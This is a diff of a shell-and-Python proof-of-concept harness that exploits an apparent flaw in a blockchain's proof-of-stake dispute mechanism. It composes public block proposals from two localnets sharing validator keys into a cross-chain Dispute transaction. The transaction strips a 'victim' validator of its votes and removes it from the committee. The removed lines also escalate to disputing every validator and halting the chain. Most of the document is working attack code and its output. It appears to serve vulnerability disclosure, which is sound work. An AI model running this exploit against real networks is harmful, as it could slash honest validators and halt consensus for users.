-                os.makedirs(os.path.dirname(d), exist_ok=True)
-                try: shutil.copyfile(s, d); copied += 1
-                except Exception: pass
-        # Fresh ledgers: B must be a NEW chain, not a copy of A's history.
-        for rel in ("pos_db/db", "blockchain_data/blockchain_db",
-                    "blockchain_data/storage_db"):
-            p = os.path.join(tmp, f"node{i}", rel)
-            if os.path.isdir(p):
-                shutil.rmtree(p, ignore_errors=True)
-    try:
-        shutil.copyfile(os.path.join(src, "initial_nodes.json"),
-                        os.path.join(tmp, "initial_nodes.json")); copied += 1
-    except Exception: pass
-
-    started = sum(_start(net, i) for i in range(n))
-    print(f"  stopped={stopped}/{n} started={started}/{n} files_copied={copied}")
-    time.sleep(8)
-    try:
-        connect_sample_nodes(net.nodes, net.log); sync_blocks(net.nodes)
-        start_p2p_connection(net.nodes)
-    except Exception as e:
-        print(f"  reconnect: {e}")
-
-    if keyset(net_info(tmp)) == A["keyset"]:
-        print("  transplant OK: both chains now register the same validator keys.")
-        return True, "transplanted"
-    return False, "transplant-ineffective"
 
 
 def test_net_b(network):
@@ -973,16 +877,6 @@ def test_net_b(network):
         ls = tail(poslog).splitlines()
         return (sum(1 for l in ls if "Dispute" in l and "process_test_command" in l),
                 sum(1 for l in ls if "Dispute" in l and "process_test_command" not in l))
-    def ctx(sel):
-        for meth in ("cfx_call", "call"):
-            f = getattr(client, meth, None)
-            if f is None: continue
-            for args in (({"to": CTX, "data": sel}, "latest_state"),
-                         ({"to": CTX, "data": sel},)):
-                try: return int(f(*args), 16)
-                except TypeError: continue
-                except Exception: return None
-        return None
     def copy_logs(tag=""):
         for i in range(len(nodes)):
             s = os.path.join(tmp, f"node{i}", "pos.log")
@@ -1003,74 +897,66 @@ def test_net_b(network):
     client.generate_empty_blocks(60)
     wait_until(lambda: int(client.pos_status()["epoch"], 0) >= 2, timeout=180)
 
-    shared, how = ensure_shared_keys(network)
-    if not shared:
-        return blocked(how)
-
     infos = net_info(tmp)
-    keys_b = [key_candidates(tmp, i) for i in range(len(infos))]
-    # Prefer A's key material (identical keys), fall back to B's own files.
-    keys = [A["keys"][i] + keys_b[i] if i < len(A["keys"]) else keys_b[i]
-            for i in range(len(infos))]
-    if not keys[0]:
-        return blocked("no-validator-key-material",
-                       searched="pos_db/secure_storage.json, net_config/pos_key")
+    if keyset(infos) != A["keyset"]:
+        return blocked("validator-keys-differ",
+                       note="key reuse is the precondition of the finding; this "
+                            "framework generates fresh genesis keys per network",
+                       netA=A["keyset"][:1], netB=keyset(infos)[:1])
+    print("  genesis keys IDENTICAL across both networks (operator key reuse).")
 
-    tb = tips(client); assert tb, "network B produced no consensus blocks"
-    hb = max(tb)
-    epoch = int(client.pos_status()["epoch"], 0)
-    prop_round = max(hb, A["tip_round"]) + 1
+    index_b, diag_b = harvest(node0, client)
+    print(f"  netB decoded blocks: {diag_b['decoded']}  methods OK: {diag_b['methods_ok']}")
+    if not A["blocks"] or not index_b:
+        return blocked("harvest-unavailable",
+                       netA_decoded=len(A["blocks"]), netB_decoded=diag_b["decoded"],
+                       netA_methods=A["harvest_diag"]["methods_tried"],
+                       netB_methods=diag_b["methods_tried"],
+                       response_keys=diag_b["response_keys"][:25],
+                       note="no RPC exposes full BCS Proposal bytes on this checkout")
 
-    def compose(i, ep):
-        """One honest Proposal per network for validator i, at (ep, round)."""
-        r = subprocess.run(
-            [os.environ["LEADC_CROSS"], infos[i]["bls_key"], infos[i]["vrf_key"],
-             str(ep), str(prop_round),
-             A["tip_hash"], str(A["tip_round"]), tb[hb], str(hb)] + keys[i],
-            capture_output=True, text=True)
-        if r.returncode != 0:
-            print(f"  composer exit={r.returncode}: {r.stderr.strip()[:300]}")
-            return None
-        return json.loads(r.stdout.strip())
+    # Find a (epoch, round) present on BOTH chains with distinct block ids.
+    idx_a = {(b["epoch"], b["round"]): b for b in A["blocks"]}
+    common = [k for k in sorted(idx_a) if k in index_b
+              and idx_a[k]["id"] != index_b[k]["id"]
+              and idx_a[k]["author"] == index_b[k]["author"]
+              and idx_a[k]["author"] is not None]
+    if not common:
+        return blocked("no-overlapping-epoch-round",
+                       netA_keys=sorted(idx_a)[:10], netB_keys=sorted(index_b)[:10])
+    key = common[0]
+    ba, bb = idx_a[key], index_b[key]
+    victim_key = next(v for v in infos
+                      if v["bls_key"].replace("0x", "").lower()
+                      == A["validators"][0]["bls_key"].replace("0x", "").lower())
 
-    g = compose(0, epoch)
-    if g is None:
-        return blocked("key-match-failed", candidates=len(keys[0]),
-                       hint="validator key present but not parseable as ConsensusPrivateKey")
-    victim = g["address"]
-    addrs = [victim]
-    others = []
-    for i in range(1, len(infos)):
-        gi = compose(i, epoch)
-        if gi: others.append((i, gi["address"], gi["payload"]))
-        addrs.append(gi["address"] if gi else None)
-    addrs = [a for a in addrs if a]
-
-    banner("EVIDENCE — two PUBLIC blocks, one from each live network")
-    print(f"  victim (node0)     : {victim}")
-    print(f"  network A tip      : round={A['tip_round']} {A['tip_hash'][:24]}...")
-    print(f"  network B tip      : round={hb} {tb[hb][:24]}...")
-    print(f"  chain A block id   : {g['block_a']}")
-    print(f"  chain B block id   : {g['block_b']}")
-    print(f"  epoch / round      : {g['epoch']} / {g['round']}")
-    print("  signatures         : genuine, by the victim, one per chain")
+    banner("COMPOSE — two PUBLIC blocks, one from each live network. No victim key.")
+    r = subprocess.run([COMPOSER, "pair", victim_key["bls_key"], victim_key["vrf_key"],
+                        ba["hex"], bb["hex"]], capture_output=True, text=True)
+    if r.returncode != 0:
+        return blocked("compose-failed", stderr=r.stderr.strip()[:400])
+    g = json.loads(r.stdout.strip())
+    victim, payload, ctrl = g["address"], g["payload"], g["control_payload"]
+    print(f"  victim            : {victim}")
+    print(f"  epoch / round     : {g['epoch']} / {g['round']}")
+    print(f"  chain A block id  : {g['block_a']}")
+    print(f"  chain B block id  : {g['block_b']}")
+    print("  signatures        : genuine, made by the victim on each chain")
     print("  attacker key material used: NONE")
-    print("  key sharing        : " + how)
 
+    addrs = [victim]
     banner("BEFORE EXPLOIT — network B")
     before = {a: acct(a) for a in addrs}
     for a in addrs:
-        print(f"  {a[:20]}.. availableVotes={int(before[a]['availableVotes'],0):<6} "
-              f"locked={int(before[a]['locked'],0)}")
+        print(f"  {a[:20]}.. availableVotes={int(before[a]['availableVotes'],0)}")
     cb = committee()
-    print(f"  committee members={len(cb['nodes'])} "
-          f"total_power={int(cb['totalVotingPower'],0)}")
+    print(f"  committee members={len(cb['nodes'])} total_power={int(cb['totalVotingPower'],0)}")
     v_before = avail(victim); assert v_before > 0
 
     banner("ATTACK — one ordinary Dispute transaction, CIP-173 ACTIVE")
     landed, att, ok, err = force_sweep(
-        nodes, client, lambda ep: (compose(0, ep) or {}).get("payload"),
-        lambda: avail(victim), lambda: tips(client), live, chosen, "netB")
+        nodes, client, payload, lambda: avail(victim),
+        lambda: tips(client), live, chosen, "netB")
     ing, blk = counts()
     print(f"\n  force_propose OK={ok} ERR={err} attempts={att}")
     print(f"  dispute_ingress={ing} dispute_in_block={blk}")
@@ -1079,21 +965,13 @@ def test_net_b(network):
         assert False, "composed cross-chain dispute never committed — see logs"
 
     banner("AFTER EXPLOIT — network B")
-    after = {a: acct(a) for a in addrs}
-    for a in addrs:
-        b, n = int(before[a]["availableVotes"], 0), int(after[a]["availableVotes"], 0)
-        tag = "   <-- VICTIM" if a == victim else ""
-        print(f"  {a[:20]}.. {b} -> {n}{tag}")
-    collateral = [a for a in addrs if a != victim
-                  and int(before[a]["availableVotes"], 0) != int(after[a]["availableVotes"], 0)]
-    assert not collateral, f"collateral change on {collateral} — re-run"
+    print(f"  victim availableVotes : {v_before} -> {avail(victim)}")
     assert avail(victim) == 0
-    print("\n  >>> ACCEPTED with CIP-173 ACTIVE.")
+    print("  >>> ACCEPTED with CIP-173 ACTIVE.")
     print("  >>> The victim signed ONE proposal per round on EACH network.")
     print("  >>> It equivocated on NEITHER. The pair was composed across chains.")
-    print("  >>> Attribution: ONLY the targeted validator changed.")
 
-    banner("IMPACT 1 — victim excluded from the next-term committee")
+    banner("IMPACT — victim excluded from the next-term committee")
     ep0 = int(client.pos_status()["epoch"], 0)
     advanced = False; dl = time.time() + 300
     while time.time() < dl:
@@ -1102,75 +980,33 @@ def test_net_b(network):
     assert advanced, "PoS term did not advance within 300s"
     ca = committee()
     print(f"  epoch {ep0} -> {int(client.pos_status()['epoch'],0)}")
-    print(f"  committee members={len(ca['nodes'])} "
-          f"total_power={int(ca['totalVotingPower'],0)}")
+    print(f"  committee members={len(ca['nodes'])} total_power={int(ca['totalVotingPower'],0)}")
     present = victim.replace("0x", "").lower() in json.dumps(ca).lower()
     print(f"  victim present in committee: {present}")
     assert not present, "victim re-elected despite the dispute"
-    print("  >>> IMPACT 1 CONFIRMED on a live network.")
-
-    if HALT and others:
-        banner("IMPACT 2 — dispute the remaining validators, then observe HALT")
-        for i, addr, _ in others:
-            l, at, o, e = force_sweep(
-                nodes, client, lambda ep, i=i: (compose(i, ep) or {}).get("payload"),
-                lambda a=addr: avail(a), lambda: tips(client), live, chosen, f"node{i}")
-            print(f"  node{i}: landed={l} attempts={at} ok={o} err={e} available={avail(addr)}")
-        assert all(avail(a) == 0 for a in addrs), "not all validators forfeited"
-        epA = int(client.pos_status()["epoch"], 0)
-        moved = False; dl = time.time() + 300
-        while time.time() < dl:
-            client.generate_empty_blocks(10); time.sleep(2)
-            if int(client.pos_status()["epoch"], 0) > epA: moved = True; break
-        assert moved, "epoch never advanced — halt watch would be meaningless"
-        epB = int(client.pos_status()["epoch"], 0)
-        ca2 = committee()
-        n2, p2 = len(ca2["nodes"]), int(ca2["totalVotingPower"], 0)
-        h1 = int(client.pos_status()["latestCommitted"], 0)
-        f1, w1 = ctx(SEL_FINALIZED), ctx(SEL_EPOCHNUM)
-        print(f"  boundary reached: epoch {epA} -> {epB}")
-        print(f"  committee members={n2} total_power={p2}")
-        print(f"  before watch: finalizedEpochNumber={f1} epochNumber={w1}")
-        t_end = time.time() + 60
-        while time.time() < t_end:
-            client.generate_empty_blocks(10); time.sleep(3)
-            st = client.pos_status()
-            epC, h2 = int(st["epoch"], 0), int(st["latestCommitted"], 0)
-            f2, w2 = ctx(SEL_FINALIZED), ctx(SEL_EPOCHNUM)
-            halted = (epC == epB and h2 == h1)
-            print(f"  after watch: epoch {epB}->{epC} committed {h1}->{h2} halted={halted}")
-            print(f"  user-facing: finalizedEpochNumber={f2} epochNumber={w2}", flush=True)
-            assert (n2 == 0 or p2 == 0) and halted, "expected empty committee AND halt"
-            if None not in (f1, f2, w1, w2):
-                assert f2 == f1, "finalizedEpochNumber must freeze"
-                assert w2 > w1, "PoW epochNumber must keep advancing"
-                print(f"  >>> USER-FACING HALT: finalizedEpochNumber stuck at {f2}")
-                print(f"      while PoW advanced {w1} -> {w2}.")
-            break
 
     banner("NEGATIVE CONTROL — single-chain pair (identical block ids)")
     try:
         by = tips(client); h = max(by)
         for n in nodes:
-            try: n.test_posForcePropose(hex(h + 1), by[h], [g["control_payload"]])
+            try: n.test_posForcePropose(hex(h + 1), by[h], [ctrl])
             except Exception: pass
         client.generate_empty_blocks(20); time.sleep(3)
-        print("  submitted. Rejection is asserted deterministically in Phase 1")
-        print("  (single-chain pair -> None, foreign author -> None).")
+        print("  submitted; rejection is asserted deterministically in Phase 1")
     except Exception as e:
         print(f"  control submission skipped: {e}")
 
     copy_logs()
-    json.dump({"passed": True, "key_sharing": how,
-               "netA_tip": A["tip_hash"], "netB_tip": tb[hb],
+    json.dump({"passed": True, "epoch": g["epoch"], "round": g["round"],
                "block_a": g["block_a"], "block_b": g["block_b"]},
               open(os.path.join(outdir, "phase2-status.json"), "w"))
 
     banner("RESULT")
     print("  TWO independent 4-node localnets registering the SAME validator keys.")
-    print("  Evidence composed from each network's REAL consensus tip.")
-    print("  Dispute ACCEPTED on network B with CIP-173 ACTIVE.")
-    print("  Victim excluded from the next-term committee; clean attribution.")
+    print("  Two PUBLIC Proposals harvested while both networks were RUNNING.")
+    print("  Zero victim key material used by the attacker.")
+    print("  Composed Dispute ACCEPTED on network B with CIP-173 ACTIVE.")
+    print("  Victim excluded from the next-term committee.")
     print("  Full fund-lock cycle and halt escalation proven in Phase 1.")
     print("  RESULT: LEAD C CONFIRMED ON TWO LIVE NETWORKS\n", flush=True)
 PY
@@ -1180,7 +1016,7 @@ python -c "from integration_tests.test_framework.util import wait_until, connect
 echo "      suite written"
 
 # ---------------------------------------------------------------------------
-# [6/8] Run network A, then network B
+# [6/7] Run network A, then network B
 # ---------------------------------------------------------------------------
 run_net() {
   local label="$1" test="$2" tries="$3" i log rc
@@ -1192,7 +1028,7 @@ run_net() {
       --tb=short --conflux-nocleanup > "$log" 2>&1
     rc=$?
     set -e
-    grep -E "NETWORK|real tip|key candidates|genesis keys|transplant|EVIDENCE|chain A block|chain B block|BEFORE|AFTER|force_propose OK=|dispute_ingress=|committee|present in committee|IMPACT|halted=|BLOCKED|reason:|RESULT|AssertionError|^error" \
+    grep -E "NETWORK|genesis keys|methods |hex candidates|decoded blocks|usable|HARVEST|EVIDENCE|COMPOSE|chain A block|chain B block|BEFORE|AFTER|force_propose OK=|dispute_ingress=|committee|present in committee|BLOCKED|reason:|RESULT|AssertionError|^error" \
       "$log" | sed 's/^/    /' || true
     if [ "$rc" -eq 0 ]; then
       echo "    >>> $label PASS on attempt $i"
@@ -1203,19 +1039,16 @@ run_net() {
   return 1
 }
 
-echo "[6/8] NETWORK A..."
+echo "[6/7] NETWORK A (harvest)..."
 A_OK=0; run_net "netA" "test_leadc_net_a.py" "$POC_TRIES" && A_OK=1 || true
 B_OK=0
 if [ "$A_OK" -eq 1 ]; then
-  echo ""; echo "[7/8] NETWORK B (compose + attack + impact)..."
+  echo ""; echo "[7/7] NETWORK B (compose + attack + impact)..."
   run_net "netB" "test_leadc_net_b.py" "$POC_TRIES" && B_OK=1 || true
 else
-  echo "[7/8] NETWORK B skipped: network A did not complete"
+  echo "[7/7] NETWORK B skipped: network A did not complete"
 fi
 
-# ---------------------------------------------------------------------------
-# [8/8] Verdict
-# ---------------------------------------------------------------------------
 echo ""
 echo "=================================================================="
 echo " FINAL VERDICT"
@@ -1229,7 +1062,6 @@ else echo "see logs"; fi
 echo ""
 echo "   $OUT/phase1.txt"
 echo "   $OUT/netA-PASS.txt   $OUT/netB-PASS.txt"
-echo "   $OUT/chain-binding.txt   $OUT/preflight.txt"
-echo "   $OUT/netA.json   $OUT/phase2-status.json"
+echo "   $OUT/chain-binding.txt   $OUT/netA.json   $OUT/phase2-status.json"
 echo "=================================================================="
 exit $P1
